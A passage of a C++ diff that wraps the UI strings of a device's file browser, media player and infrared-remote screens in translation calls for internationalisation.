         kind = hits.empty() ? view::StatusPillKind::Missing : view::StatusPillKind::Ok;
     });
@@ -3941,7 +3934,7 @@ Screen make_unit_scroll(VM& vm, AssetManager& assets) {
         {"install", "see Unit_Scroll README"},
         {"docs", "modules_scripts/.../README.md"},
     };
-    return make_info_card(vm, assets, "Unit Scroll", std::move(fields), state,
+    return make_info_card(vm, assets, tr("Unit Scroll"), std::move(fields), state,
                           active ? view::StatusPillKind::Ok : view::StatusPillKind::Missing);
 }
 
@@ -4069,28 +4062,28 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
             }
         }
         if (!split_root_rel(arg, root, rel)) {
-            return make_info(vm, assets, "Files", "Bad path");
+            return make_info(vm, assets, tr("Files"), "Bad path");
         }
         // Current-directory ops may have empty rel (the mount root itself).
         if (rel.empty() && st.name != "paste" && st.name != "newfile" && st.name != "donewfile" &&
             st.name != "props") {
-            return make_info(vm, assets, "Files", "Bad path");
+            return make_info(vm, assets, tr("Files"), "Bad path");
         }
         std::string err;
         const std::string path = platform::resolve_under_root(root, rel, err);
         if (path.empty() || !platform::path_is_under_root(root, path)) {
-            return make_info(vm, assets, "Files",
+            return make_info(vm, assets, tr("Files"),
                              "Path rejected: " + (err.empty() ? std::string("escapes root") : err));
         }
 
         if (st.name == "preview") {
             std::ifstream in(path, std::ios::binary);
-            if (!in) return make_info(vm, assets, "Preview", "Cannot open");
+            if (!in) return make_info(vm, assets, tr("Preview"), "Cannot open");
             std::string data(4096, '\0');
             in.read(data.data(), static_cast<std::streamsize>(data.size()));
             data.resize(static_cast<size_t>(std::max<std::streamsize>(0, in.gcount())));
             if (data.empty() || looks_binary(data)) {
-                return make_info(vm, assets, shorten(rel, 28), "(binary/empty)");
+                return make_info(vm, assets, shorten(rel, 28), tr("(binary/empty)"));
             }
             return make_info(vm, assets, shorten(rel, 28), data);
         }
@@ -4121,28 +4114,28 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
             if (is_csv_name(rel)) return open_sheet(true);
             std::error_code ec;
             if (!fs::is_regular_file(path, ec)) {
-                return make_info(vm, assets, "Edit", "Not a file");
+                return make_info(vm, assets, tr("Edit"), "Not a file");
             }
             const auto sz = fs::file_size(path, ec);
-            if (ec) return make_info(vm, assets, "Edit", "Unreadable");
+            if (ec) return make_info(vm, assets, tr("Edit"), "Unreadable");
             if (sz > screen::FileTextScreen::kMaxBytes) {
-                return make_info(vm, assets, "Edit", "File too large (max 32 KiB)");
+                return make_info(vm, assets, tr("Edit"), "File too large (max 32 KiB)");
             }
             std::string data;
             if (sz > 0) {
                 std::ifstream in(path, std::ios::binary);
-                if (!in) return make_info(vm, assets, "Edit", "Cannot open");
+                if (!in) return make_info(vm, assets, tr("Edit"), "Cannot open");
                 data.assign(static_cast<size_t>(sz), '\0');
                 in.read(data.data(), static_cast<std::streamsize>(data.size()));
                 data.resize(static_cast<size_t>(std::max<std::streamsize>(0, in.gcount())));
-                if (looks_binary(data)) return make_info(vm, assets, "Edit", "Binary file");
+                if (looks_binary(data)) return make_info(vm, assets, tr("Edit"), "Binary file");
             }
             return std::make_unique<screen::FileTextScreen>(vm, assets, root, rel, std::move(data));
         }
 
         if (st.name == "rename") {
             const std::string cur = base_name(rel);
-            return make_prompt(vm, assets, "Rename", "new name (one line)", cur,
+            return make_prompt(vm, assets, tr("Rename"), tr("new name (one line)"), cur,
                                [&vm, id, root, rel](const std::string& v) {
                                    const std::string name = trim(v);
                                    if (name.empty() || name.find('/') != std::string::npos || name == "." ||
@@ -4157,67 +4150,67 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
         if (st.name == "dorename") {
             const std::string newname = trim(extra);
             if (newname.empty() || newname.find('/') != std::string::npos) {
-                return make_info(vm, assets, "Rename", "Invalid name");
+                return make_info(vm, assets, tr("Rename"), "Invalid name");
             }
             const std::string dest_rel = parent_rel(rel).empty() ? newname : (parent_rel(rel) + "/" + newname);
             std::string derr;
             const std::string dest = platform::resolve_under_root(root, dest_rel, derr);
             if (dest.empty() || !platform::path_is_under_root(root, dest)) {
-                return make_info(vm, assets, "Rename",
+                return make_info(vm, assets, tr("Rename"),
                                  "Path rejected: " + (derr.empty() ? std::string("escapes root") : derr));
             }
             std::error_code ec;
-            if (fs::exists(dest, ec)) return make_info(vm, assets, "Rename", "Already exists");
+            if (fs::exists(dest, ec)) return make_info(vm, assets, tr("Rename"), "Already exists");
             fs::rename(path, dest, ec);
-            if (ec) return make_info(vm, assets, "Rename", "Failed: " + ec.message());
+            if (ec) return make_info(vm, assets, tr("Rename"), "Failed: " + ec.message());
             return make_files_browser(vm, assets, Stage{"browse", join_root_rel(root, parent_rel(rel))});
         }
 
         if (st.name == "paste") {
             auto& clip = file_clip();
-            if (!clip.has) return make_info(vm, assets, "Paste", "Clipboard empty");
+            if (!clip.has) return make_info(vm, assets, tr("Paste"), tr("Clipboard empty"));
             std::string serr;
             const std::string src = platform::resolve_under_root(clip.root, clip.rel, serr);
             if (src.empty() || !platform::path_is_under_root(clip.root, src)) {
                 clip.has = false;
-                return make_info(vm, assets, "Paste", "Source rejected");
+                return make_info(vm, assets, tr("Paste"), "Source rejected");
             }
             const std::string name = base_name(clip.rel);
-            if (name.empty()) return make_info(vm, assets, "Paste", "Bad source name");
+            if (name.empty()) return make_info(vm, assets, tr("Paste"), "Bad source name");
             const std::string dest_rel = rel.empty() ? name : (rel + "/" + name);
             std::string derr;
             const std::string dest = platform::resolve_under_root(root, dest_rel, derr);
             if (dest.empty() || !platform::path_is_under_root(root, dest)) {
-                return make_info(vm, assets, "Paste",
+                return make_info(vm, assets, tr("Paste"),
                                  "Dest rejected: " + (derr.empty() ? std::string("escapes root") : derr));
             }
             std::error_code ec;
-            if (fs::exists(dest, ec)) return make_info(vm, assets, "Paste", "Already exists");
+            if (fs::exists(dest, ec)) return make_info(vm, assets, tr("Paste"), "Already exists");
             if (path_is_under_path(src, dest)) {
-                return make_info(vm, assets, "Paste", "Cannot paste into itself");
+                return make_info(vm, assets, tr("Paste"), "Cannot paste into itself");
             }
             if (clip.cut) {
                 fs::rename(src, dest, ec);
                 if (ec) {
                     // Cross-device rename may fail; fall back to copy+remove.
                     fs::copy(src, dest, fs::copy_options::recursive | fs::copy_options::overwrite_existing, ec);
-                    if (ec) return make_info(vm, assets, "Paste", "Move failed: " + ec.message());
+                    if (ec) return make_info(vm, assets, tr("Paste"), "Move failed: " + ec.message());
                     fs::remove_all(src, ec);
                 }
                 clip.has = false;
             } else {
                 fs::copy(src, dest, fs::copy_options::recursive | fs::copy_options::overwrite_existing, ec);
-                if (ec) return make_info(vm, assets, "Paste", "Copy failed: " + ec.message());
+                if (ec) return make_info(vm, assets, tr("Paste"), "Copy failed: " + ec.message());
             }
             return make_files_browser(vm, assets, Stage{"browse", join_root_rel(root, rel)});
         }
 
         if (st.name == "newfile") {
-            return make_prompt(vm, assets, "New file", "name.txt / .md / .json / …", "",
+            return make_prompt(vm, assets, tr("New file"), "name.txt / .md / .json / …", "", // i18n-ignore: names
                                [&vm, id, root, rel](const std::string& v) {
                                    const std::string name = trim(v);
                                    if (!is_text_filename(name)) {
-                                       nav_info(vm, "Use a text name (.txt .md .json …)");
+                                       nav_info(vm, tr("Use a text name (.txt .md .json …)"));
                                        return;
                                    }
                                    nav(vm, id, "donewfile", join_root_rel(root, rel) + "|" + name);
@@ -4227,20 +4220,20 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
         if (st.name == "donewfile") {
             const std::string newname = trim(extra);
             if (!is_text_filename(newname)) {
-                return make_info(vm, assets, "New file", "Use a text name (.txt .md .json …)");
+                return make_info(vm, assets, tr("New file"), tr("Use a text name (.txt .md .json …)"));
             }
             const std::string dest_rel = rel.empty() ? newname : (rel + "/" + newname);
             std::string derr;
             const std::string dest = platform::resolve_under_root(root, dest_rel, derr);
             if (dest.empty() || !platform::path_is_under_root(root, dest)) {
-                return make_info(vm, assets, "New file",
+                return make_info(vm, assets, tr("New file"),
                                  "Path rejected: " + (derr.empty() ? std::string("escapes root") : derr));
             }
             std::error_code ec;
-            if (fs::exists(dest, ec)) return make_info(vm, assets, "New file", "Already exists");
+            if (fs::exists(dest, ec)) return make_info(vm, assets, tr("New file"), "Already exists");
             {
                 std::ofstream out(dest, std::ios::binary | std::ios::trunc);
-                if (!out) return make_info(vm, assets, "New file", "Cannot create");
+                if (!out) return make_info(vm, assets, tr("New file"), "Cannot create");
             }
             return make_files_browser(vm, assets, Stage{"edit", join_root_rel(root, dest_rel)});
         }
@@ -4252,15 +4245,15 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
             if (!is_dir) {
                 uintmax_t sz = fs::file_size(path, ec);
                 screen::InfoScreen::Fields fields = {
-                    {"Name", name},
-                    {"Path", shorten(rel, 40)},
-                    {"Type", "File"},
-                    {"Size", fmt_bytes(ec ? 0 : sz)},
+                    {N_("Name"), name},
+                    {N_("Path"), shorten(rel, 40)},
+                    {N_("Type"), tr("File")},
+                    {N_("Size"), fmt_bytes(ec ? 0 : sz)},
                 };
-                return make_info_card(vm, assets, "Properties", std::move(fields));
+                return make_info_card(vm, assets, tr("Properties"), std::move(fields));
             }
             // Folder totals off the UI thread, capped so a deep tree does not freeze.
-            return make_info_card(vm, assets, "Properties",
+            return make_info_card(vm, assets, tr("Properties"),
                                   [path, name, rel](Cancel& cancel, screen::InfoScreen::Fields& out,
                                                     std::string& status, view::StatusPillKind& kind) {
                                       size_t files = 0;
@@ -4284,13 +4277,13 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
                                           else ++files;
                                       }
                                       out = {
-                                          {"Name", name},
-                                          {"Path", shorten(rel, 40)},
-                                          {"Type", "Folder"},
-                                          {"Files", std::to_string(files) + (partial ? "+" : "")},
-                                          {"Folders", std::to_string(folders) + (partial ? "+" : "")},
+                                          {N_("Name"), name},
+                                          {N_("Path"), shorten(rel, 40)},
+                                          {N_("Type"), tr("Folder")},
+                                          {N_("Files"), std::to_string(files) + (partial ? "+" : "")},
+                                          {N_("Folders"), std::to_string(folders) + (partial ? "+" : "")},
                                       };
-                                      status = partial ? "partial" : "OK";
+                                      status = partial ? N_("partial") : "OK";
                                       kind = view::StatusPillKind::Ok;
                                   });
         }
@@ -4298,39 +4291,39 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
         if (st.name == "file") {
             // Legacy file options page — keep for any stale navigation.
             std::vector<MenuEntry> e;
-            e.push_back(stage_entry(vm, id, "Preview", "preview", join_root_rel(root, rel)));
-            e.push_back(stage_entry(vm, id, "Delete...", "confirmdel", join_root_rel(root, rel)));
-            e.push_back(stage_entry(vm, id, "Back", "browse", join_root_rel(root, parent_rel(rel))));
+            e.push_back(stage_entry(vm, id, tr("Preview"), "preview", join_root_rel(root, rel)));
+            e.push_back(stage_entry(vm, id, tr("Delete..."), "confirmdel", join_root_rel(root, rel)));
+            e.push_back(stage_entry(vm, id, tr("Back"), "browse", join_root_rel(root, parent_rel(rel))));
             return make_options(vm, assets, shorten(rel, 28), std::move(e));
         }
 
         if (st.name == "confirmdel") {
             std::vector<MenuEntry> e;
-            e.push_back(stage_entry(vm, id, "Yes, delete", "dodel", join_root_rel(root, rel)));
-            e.push_back(stage_entry(vm, id, "No", "browse", join_root_rel(root, parent_rel(rel))));
-            return make_options(vm, assets, "Delete?", std::move(e));
+            e.push_back(stage_entry(vm, id, tr("Yes, delete"), "dodel", join_root_rel(root, rel)));
+            e.push_back(stage_entry(vm, id, tr("No"), "browse", join_root_rel(root, parent_rel(rel))));
+            return make_options(vm, assets, tr("Delete?"), std::move(e));
         }
 
         // dodel
         {
             std::error_code ec;
             fs::remove_all(path, ec);
-            if (ec) return make_info(vm, assets, "Delete", "Failed: " + ec.message());
+            if (ec) return make_info(vm, assets, tr("Delete"), "Failed: " + ec.message());
             return make_files_browser(vm, assets, Stage{"browse", join_root_rel(root, parent_rel(rel))});
         }
     }
 
     if (st.name == "browse") {
         std::string root, rel;
-        if (!split_root_rel(st.arg, root, rel)) return make_info(vm, assets, "Files", "Bad root");
+        if (!split_root_rel(st.arg, root, rel)) return make_info(vm, assets, tr("Files"), "Bad root");
         std::string err;
         const std::string dir = platform::resolve_under_root(root, rel, err);
         if (dir.empty() || !platform::path_is_under_root(root, dir)) {
-            return make_info(vm, assets, "Files",
+            return make_info(vm, assets, tr("Files"),
                              "Path rejected: " + (err.empty() ? std::string("escapes root") : err));
         }
         std::error_code ec;
-        if (!fs::is_directory(dir, ec)) return make_info(vm, assets, "Files", "Not a directory");
+        if (!fs::is_directory(dir, ec)) return make_info(vm, assets, tr("Files"), "Not a directory");
 
         struct Row {
             std::string name;
@@ -4365,13 +4358,13 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
         };
         std::vector<MenuEntry> e;
         std::vector<Meta> meta;
-        e.push_back({"Root: " + shorten(root, 40), [&vm]() { vm.go_back(); }});
+        e.push_back({sfmt(tr("Root: %s"), shorten(root, 40).c_str()), [&vm]() { vm.go_back(); }});
         meta.push_back({false, false, {}, {}});
         if (!rel.empty()) {
             e.push_back(stage_entry(vm, id, "../", "browse", join_root_rel(root, parent_rel(rel))));
             meta.push_back({false, false, {}, {}});
         } else {
-            e.push_back(stage_entry(vm, id, "Change root...", "roots"));
+            e.push_back(stage_entry(vm, id, tr("Change root..."), "roots"));
             meta.push_back({false, false, {}, {}});
         }
         for (const auto& r : rows) {
@@ -4386,7 +4379,7 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
             }
         }
 
-        auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, "Browse", std::move(e));
+        auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, tr("Browse"), std::move(e));
         const bool can_paste = file_clip().has;
         scr->set_tab_menu([&vm, id, root, rel, meta, can_paste](int i) -> std::vector<view::widgets::ContextAction> {
             const bool on_item =
@@ -4395,19 +4388,19 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
             if (on_item) {
                 const Meta& m = meta[static_cast<size_t>(i)];
                 const std::string joined = join_root_rel(root, m.child_rel);
-                acts.push_back({"Open", view::ICON_CHECK,
+                acts.push_back({tr("Open"), view::ICON_CHECK,
                                 [&vm, id, joined, is_dir = m.is_dir, csv = !m.is_dir && is_csv_name(m.label)]() {
                                     const char* stage = is_dir ? "browse" : (csv ? "sheet" : "preview");
                                     nav(vm, id, stage, joined);
                                 }});
-                acts.push_back({"Copy", view::ICON_INFO, [root, child = m.child_rel]() {
+                acts.push_back({tr("Copy"), view::ICON_INFO, [root, child = m.child_rel]() {
                                     auto& c = file_clip();
                                     c.has = true;
                                     c.cut = false;
                                     c.root = root;
                                     c.rel = child;
                                 }});
-                acts.push_back({"Cut", view::ICON_MINUS,
+                acts.push_back({tr("Cut"), view::ICON_MINUS,
                                 [root, child = m.child_rel]() {
                                     auto& c = file_clip();
                                     c.has = true;
@@ -4416,25 +4409,25 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
                                     c.rel = child;
                                 },
                                 true});
-                acts.push_back({"Rename", view::ICON_PDA_NOTES,
+                acts.push_back({tr("Rename"), view::ICON_PDA_NOTES,
                                 [&vm, id, joined]() { nav(vm, id, "rename", joined); }});
                 if (!m.is_dir) {
                     acts.push_back(
-                        {"Edit", view::ICON_PDA_NOTES, [&vm, id, joined]() { nav(vm, id, "edit", joined); }});
+                        {tr("Edit"), view::ICON_PDA_NOTES, [&vm, id, joined]() { nav(vm, id, "edit", joined); }});
                 }
-                acts.push_back({"Delete", view::ICON_MINUS,
+                acts.push_back({tr("Delete"), view::ICON_MINUS,
                                 [&vm, id, joined]() { nav(vm, id, "confirmdel", joined); }, true});
                 acts.push_back(
-                    {"Properties", view::ICON_INFO, [&vm, id, joined]() { nav(vm, id, "props", joined); }});
+                    {tr("Properties"), view::ICON_INFO, [&vm, id, joined]() { nav(vm, id, "props", joined); }});
             } else {
                 // Empty folder / nav rows: directory-scoped actions still available.
                 acts.push_back(
-                    {"Properties", view::ICON_INFO,
+                    {tr("Properties"), view::ICON_INFO,
                      [&vm, id, root, rel]() { nav(vm, id, "props", join_root_rel(root, rel)); }});
             }
-            acts.push_back({"New File", view::ICON_PLUS,
+            acts.push_back({tr("New File"), view::ICON_PLUS,
                             [&vm, id, root, rel]() { nav(vm, id, "newfile", join_root_rel(root, rel)); }});
-            acts.push_back({"Paste", view::ICON_PLUS,
+            acts.push_back({tr("Paste"), view::ICON_PLUS,
                             [&vm, id, root, rel]() { nav(vm, id, "paste", join_root_rel(root, rel)); }, false,
                             can_paste});
             acts.push_back(view::favorite_context_action(vm, {}));
@@ -4448,8 +4441,8 @@ Screen make_files_browser(VM& vm, AssetManager& assets, const Stage& st) {
     for (const auto& root : list_mount_roots()) {
         e.push_back(stage_entry(vm, id, root, "browse", root));
     }
-    if (e.empty()) e.push_back({"(no roots)", [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "Files", std::move(e));
+    if (e.empty()) e.push_back({tr("(no roots)"), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("Files"), std::move(e));
 }
 
 bool is_audio_ext(const std::string& ext) {
@@ -4459,7 +4452,7 @@ bool is_audio_ext(const std::string& ext) {
 
 Worker media_play_worker(std::string path) {
     return [path](Cancel&, const Log& log, const Status& status) {
-        status("playing");
+        status(N_("playing"));
         log(path);
         const auto ext = lower(fs::path(path).extension().string());
         if (ext != ".wav") log("non-wav: play_wav may fail");
@@ -4474,18 +4467,18 @@ Screen make_media_player(VM& vm, AssetManager& assets, const Stage& st) {
     const std::string media = ensure_subdir("media");
 
     if (st.name == "play") {
-        if (st.arg.empty()) return make_info(vm, assets, "Media", "No file");
+        if (st.arg.empty()) return make_info(vm, assets, tr("Media Player"), "No file");
         if (!platform::path_is_under_root(media, st.arg) && !platform::path_is_under_root(home_dir(), st.arg)) {
-            return make_info(vm, assets, "Media", "Path not under media/home");
+            return make_info(vm, assets, tr("Media Player"), "Path not under media/home");
         }
-        return make_run(vm, assets, "Play", media_play_worker(st.arg));
+        return make_run(vm, assets, tr("Play"), media_play_worker(st.arg));
     }
 
     auto list_audio = [&](const std::string& root, const std::string& title) -> Screen {
         std::vector<MenuEntry> e;
         std::error_code ec;
         if (!fs::is_directory(root, ec)) {
-            e.push_back({"(missing " + root + ")", [&vm]() { vm.go_back(); }});
+            e.push_back({sfmt(tr("(missing %s)"), root.c_str()), [&vm]() { vm.go_back(); }});
             return make_options(vm, assets, title, std::move(e));
         }
         std::vector<fs::path> files;
@@ -4501,17 +4494,17 @@ Screen make_media_player(VM& vm, AssetManager& assets, const Stage& st) {
             const std::string label = p.filename().string();
             e.push_back(stage_entry(vm, id, label, "play", path));
         }
-        if (e.empty()) e.push_back({"(no audio files)", [&vm]() { vm.go_back(); }});
+        if (e.empty()) e.push_back({tr("(no audio files)"), [&vm]() { vm.go_back(); }});
         return make_options(vm, assets, title, std::move(e));
     };
 
-    if (st.name == "media") return list_audio(media, "Media folder");
-    if (st.name == "home") return list_audio(home_dir(), "Home audio");
+    if (st.name == "media") return list_audio(media, tr("Media folder"));
+    if (st.name == "home") return list_audio(home_dir(), tr("Home audio"));
 
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Browse media folder", "media"));
-    e.push_back(stage_entry(vm, id, "Browse home", "home"));
-    return make_options(vm, assets, "Media Player", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Browse media folder"), "media"));
+    e.push_back(stage_entry(vm, id, tr("Browse home"), "home"));
+    return make_options(vm, assets, tr("Media Player"), std::move(e));
 }
 
 // Learn builds a remote (a list of named buttons) across several captures, then
@@ -4540,7 +4533,7 @@ std::string ir_sanitize_name(const std::string& in) {
 std::string ir_signal_desc(const tools::ir::Signal& s) {
     if (s.protocol == "NEC" || s.type == "parsed")
         return sfmt("NEC 0x%X/0x%X", static_cast<unsigned>(s.address), static_cast<unsigned>(s.command));
-    return sfmt("RAW %zu edges", s.raw_us.size());
+    return sfmt(trn("RAW %zu edge", "RAW %zu edges", s.raw_us.size()), s.raw_us.size());
 }
 
 // One-signal clipboard for copy/cut/paste between remotes.
@@ -4562,7 +4555,7 @@ std::string ir_entry_label(const tools::ir::Entry& e) {
 
 void ir_send_entry(VM& vm, const tools::ir::Entry& e) {
     const auto r = platform::send_nec_packet(e.address, e.command);
-    nav_info(vm, r.ok ? sfmt("Sent %s", e.name.c_str()) : ("Send failed: " + r.error));
+    nav_info(vm, r.ok ? sfmt(tr("Sent %s"), e.name.c_str()) : ("Send failed: " + r.error));
 }
 
 std::vector<std::string> ir_split_pipe(const std::string& s) {
@@ -4634,7 +4627,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
         std::string cur;
         if (load(file, sig, err) && idx >= 0 && idx < static_cast<int>(sig.size()))
             cur = sig[static_cast<size_t>(idx)].name;
-        return make_prompt(vm, assets, "Button name", "rename button (no spaces)", cur,
+        return make_prompt(vm, assets, tr("Button name"), tr("rename button (no spaces)"), cur,
                            [&vm, id, file, idx](const std::string& v) {
                                nav(vm, id, "dorenbtn", file + "|" + std::to_string(idx) + "|" + ir_sanitize_name(v));
                            });
@@ -4650,7 +4643,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
         return make_ir_use(vm, assets, Stage{"open", file});
     }
     if (st.name == "rescan") {
-        return make_run(vm, assets, "Rescan button", ir_learn_worker(),
+        return make_run(vm, assets, tr("Rescan button"), ir_learn_worker(),
                         [&vm, id, file, idx](bool cancelled) {
                             bool have = false;
                             {
@@ -4686,7 +4679,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
     }
     // Add a brand-new button: scan -> name -> append to this remote.
     if (st.name == "addscan") {
-        return make_run(vm, assets, "Scan new button", ir_learn_worker(), [&vm, id, file](bool cancelled) {
+        return make_run(vm, assets, tr("Scan new button"), ir_learn_worker(), [&vm, id, file](bool cancelled) {
             bool have = false;
             {
                 auto& s = ir_learn_state();
@@ -4701,7 +4694,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
         });
     }
     if (st.name == "addname") {
-        return make_prompt(vm, assets, "Button name", "name the new button (no spaces)", "",
+        return make_prompt(vm, assets, tr("Button name"), tr("name the new button (no spaces)"), "",
                            [&vm, id, file](const std::string& v) {
                                nav(vm, id, "doadd", file + "|" + ir_sanitize_name(v));
                            });
@@ -4729,7 +4722,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "renremote") {
         std::string base = file;
         if (base.size() > 3 && base.substr(base.size() - 3) == ".ir") base.resize(base.size() - 3);
-        return make_prompt(vm, assets, "Remote name", "rename remote (no spaces)", base,
+        return make_prompt(vm, assets, tr("Remote name"), tr("rename remote (no spaces)"), base,
                            [&vm, id, file](const std::string& v) {
                                nav(vm, id, "dorenremote", file + "|" + ir_sanitize_name(v));
                            });
@@ -4752,7 +4745,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
     if (st.name == "open") {
         std::vector<tools::ir::Signal> signals;
         std::string err;
-        if (!load(file, signals, err)) return make_info(vm, assets, "IR Use", err.empty() ? "Cannot load" : err);
+        if (!load(file, signals, err)) return make_info(vm, assets, tr("IR Use"), err.empty() ? "Cannot load" : err);
         // Holder so a button's send action can toast on the screen (set after build).
         auto self = std::make_shared<screen::OptionsListScreen*>(nullptr);
         std::vector<MenuEntry> e;
@@ -4770,7 +4763,7 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
                     msg = "Encode failed: " + serr;
                 } else {
                     const auto r = platform::send_raw(pulses.data(), pulses.size(), hz);
-                    msg = r.ok ? ("Sent " + sig.name) : ("Send failed: " + r.error);
+                    msg = r.ok ? sfmt(tr("Sent %s"), sig.name.c_str()) : ("Send failed: " + r.error);
                 }
                 // Floating toast; stay in the remote's menu (no navigation).
                 if (*self) (*self)->show_toast(msg);
@@ -4780,13 +4773,13 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
         // Always-present "Add button" row at the bottom.
         {
             MenuEntry add;
-            add.label = "Add button";
+            add.label = tr("Add button");
             add.icon = view::ICON_PLUS;
             add.action = [&vm, id, file]() { nav(vm, id, "addscan", file); };
             e.push_back(std::move(add));
         }
         const int nbtn = static_cast<int>(signals.size());
-        auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, shorten(file, 22) + "  (Tab=edit)",
+        auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, sfmt(tr("%s  (Tab=edit)"), shorten(file, 22).c_str()),
                                                               std::move(e));
         *self = scr.get();
         const bool can_paste = ir_sig_clip().has;
@@ -4794,21 +4787,32 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
             std::vector<view::widgets::ContextAction> acts;
             if (i >= 0 && i < nbtn) {  // a button row (not the Add row)
                 const std::string fi = file + "|" + std::to_string(i);
-                acts.push_back({"Copy button", view::ICON_INFO, [&vm, id, fi]() { nav(vm, id, "copy", fi); }});
-                acts.push_back({"Cut button", view::ICON_MINUS, [&vm, id, fi]() { nav(vm, id, "cut", fi); }, true});
-                if (can_paste)
-                    acts.push_back({"Paste button", view::ICON_PLUS, [&vm, id, file]() { nav(vm, id, "paste", file); }});
-                acts.push_back({"Rename button", view::ICON_PDA_NOTES, [&vm, id, fi]() { nav(vm, id, "renbtn", fi); }});
-                acts.push_back({"Rescan button (keep name)", view::ICON_CH_GPS,
+                // i18n: max 168 px at 14
+                acts.push_back({tr("Copy button"), view::ICON_INFO, [&vm, id, fi]() { nav(vm, id, "copy", fi); }});
+                // i18n: max 150 px at 14
+                acts.push_back({tr("Cut button"), view::ICON_MINUS, [&vm, id, fi]() { nav(vm, id, "cut", fi); }, true});
+                if (can_paste) {
+                    // i18n: max 168 px at 14
+                    acts.push_back({tr("Paste button"), view::ICON_PLUS, [&vm, id, file]() { nav(vm, id, "paste", file); }});
+                }
+                // i18n: max 168 px at 14
+                acts.push_back({tr("Rename button"), view::ICON_PDA_NOTES, [&vm, id, fi]() { nav(vm, id, "renbtn", fi); }});
+                // i18n: max 168 px at 14
+                acts.push_back({tr("Rescan (keep name)"), view::ICON_CH_GPS,
                                 [&vm, id, fi]() { nav(vm, id, "rescan", fi); }});
-                acts.push_back({"Delete button", view::ICON_MINUS, [&vm, id, fi]() { nav(vm, id, "delbtn", fi); }, true});
+                // i18n: max 150 px at 14
+                acts.push_back({tr("Delete button"), view::ICON_MINUS, [&vm, id, fi]() { nav(vm, id, "delbtn", fi); }, true});
             } else if (can_paste) {  // the Add row: still allow paste
-                acts.push_back({"Paste button", view::ICON_PLUS, [&vm, id, file]() { nav(vm, id, "paste", file); }});
+                // i18n: max 168 px at 14
+                acts.push_back({tr("Paste button"), view::ICON_PLUS, [&vm, id, file]() { nav(vm, id, "paste", file); }});
             }
-            acts.push_back({"Add button", view::ICON_PLUS, [&vm, id, file]() { nav(vm, id, "addscan", file); }});
-            acts.push_back({"Rename remote", view::ICON_PDA_NOTES,
+            // i18n: max 168 px at 14
+            acts.push_back({tr("Add button"), view::ICON_PLUS, [&vm, id, file]() { nav(vm, id, "addscan", file); }});
+            // i18n: max 168 px at 14
+            acts.push_back({tr("Rename remote"), view::ICON_PDA_NOTES,
                             [&vm, id, file]() { nav(vm, id, "renremote", file); }});
-            acts.push_back({"Delete remote", view::ICON_MINUS,
+            // i18n: max 150 px at 14
+            acts.push_back({tr("Delete remote"), view::ICON_MINUS,
                             [&vm, id, file]() { nav(vm, id, "delremote", file); }, true});
             acts.push_back(view::favorite_context_action(vm, "tool:ir_use"));
             return acts;
@@ -4821,23 +4825,26 @@ Screen make_ir_use(VM& vm, AssetManager& assets, const Stage& st) {
     const auto files = tools::ir::list_learned_remotes(err);
     if (files.empty()) {
         const auto tx = platform::read_sender_info();
-        return make_info_card(vm, assets, "IR Use",
-                              {{"learned", "none"},
-                               {"emitter", tx.present ? tx.name : tx.error},
-                               {"hint", "Learn a remote first"}},
-                              tx.present ? "empty" : "missing",
+        return make_info_card(vm, assets, tr("IR Use"),
+                              {{N_("learned"), tr("none")},
+                               {N_("emitter"), tx.present ? tx.name : tx.error},
+                               {N_("hint"), tr("Learn a remote first")}},
+                              tx.present ? N_("empty") : N_("missing"),
                               tx.present ? view::StatusPillKind::Idle : view::StatusPillKind::Missing);
     }
     std::vector<MenuEntry> e;
     for (const auto& f : files) e.push_back(stage_entry(vm, id, shorten(f, 26), "open", f));
-    auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, "IR Use  (Tab=edit)", std::move(e));
+    auto scr = std::make_unique<screen::OptionsListScreen>(vm, assets, sfmt(tr("%s  (Tab=edit)"), tr("IR Use")), std::move(e));
     scr->set_tab_menu([&vm, id, files](int i) -> std::vector<view::widgets::ContextAction> {
         if (i < 0 || i >= static_cast<int>(files.size())) return {};
         const std::string f = files[static_cast<size_t>(i)];
         std::vector<view::widgets::ContextAction> acts;
-        acts.push_back({"Open", view::ICON_CHECK, [&vm, id, f]() { nav(vm, id, "open", f); }});
-        acts.push_back({"Rename remote", view::ICON_PDA_NOTES, [&vm, id, f]() { nav(vm, id, "renremote", f); }});
-        acts.push_back({"Delete remote", view::ICON_MINUS, [&vm, id, f]() { nav(vm, id, "delremote", f); }, true});
+        // i18n: max 168 px at 14
+        acts.push_back({tr("Open"), view::ICON_CHECK, [&vm, id, f]() { nav(vm, id, "open", f); }});
+        // i18n: max 168 px at 14
+        acts.push_back({tr("Rename remote"), view::ICON_PDA_NOTES, [&vm, id, f]() { nav(vm, id, "renremote", f); }});
+        // i18n: max 150 px at 14
